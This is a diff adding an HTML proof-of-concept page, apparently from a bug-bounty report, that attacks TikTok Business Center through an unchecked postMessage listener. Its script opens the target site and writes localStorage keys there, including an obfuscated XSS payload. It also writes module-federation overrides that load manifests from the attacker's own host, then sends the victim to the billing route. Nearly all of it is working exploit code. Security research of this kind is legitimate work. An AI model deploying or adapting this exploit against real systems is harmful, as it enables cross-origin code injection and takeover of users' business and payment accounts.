@@ -1,0 +1,40 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>intent-23759 — business.tiktok.com set-bc-local-storage PoC</title>
+<style>body{font:14px/1.5 system-ui;margin:2rem;max-width:60rem}pre{background:#f4f4f4;padding:.5rem;white-space:pre-wrap}button{font-size:16px;padding:.6rem 1rem}</style>
+<h1>business.tiktok.com — arbitrary localStorage write from another origin</h1>
+<p>This page is hosted on <code>https://tanknight.blog</code>. It opens the TikTok Business Center Business Suite page
+and sends <code>postMessage</code> events of type <code>set-bc-local-storage</code>. The Business Suite listener has no
+origin or source check, so the writes land in <code>localStorage</code> on the <code>https://business.tiktok.com</code> origin.</p>
+<button id="go">1. Open target and write localStorage keys</button>
+<button id="nav">2. Send victim to the payment-center route</button>
+<pre id="log"></pre>
+<script>
+var MF = JSON.stringify({overrides:{
+  "@ttbc-vmok/public-components":"https://tanknight.blog/poc/p/fb73dph2d6/vmok-manifest.json",
+  "@mmm-otrade/transaction":"https://tanknight.blog/poc/p/fb73dph2d6/vmok-manifest.json",
+  "@mmm-otrade/billing-info":"https://tanknight.blog/poc/p/fb73dph2d6/vmok-manifest.json"
+}});
+var ORG = "7725318890581983233";
+var w = null;
+function log(s){document.getElementById('log').textContent += s + "\n";}
+function send(k,v){ w.postMessage({type:'set-bc-local-storage', key:k, value:v}, '*'); log('sent set-bc-local-storage ' + k); }
+document.getElementById('go').onclick = function(){
+  w = window.open('https://business.tiktok.com/manage/business-suite/content-management?org_id=' + ORG, 'zqt');
+  log('opened target, waiting for the Business Suite sub-app to mount...');
+  setTimeout(function(){
+    send('zq23759_marker', '<img src=x onerror="self[`al${\'ert\'}`](document.domain)">');
+    send('__MF_DEVTOOLS__', MF);
+    send('__Garfish__PAYMENT_CENTER____MF_DEVTOOLS__', MF);
+    send('__Garfish__react____MF_DEVTOOLS__', MF);
+    send('__Garfish__vue____MF_DEVTOOLS__', MF);
+    log('writes delivered');
+  }, 9000);
+};
+document.getElementById('nav').onclick = function(){
+  if(!w){log('open the target first');return;}
+  w.postMessage({type:'bc-location', href:'https://business.tiktok.com/finance/transaction/billing/management?org_id=' + ORG}, '*');
+  log('sent bc-location to the payment-center route');
+};
+</script>
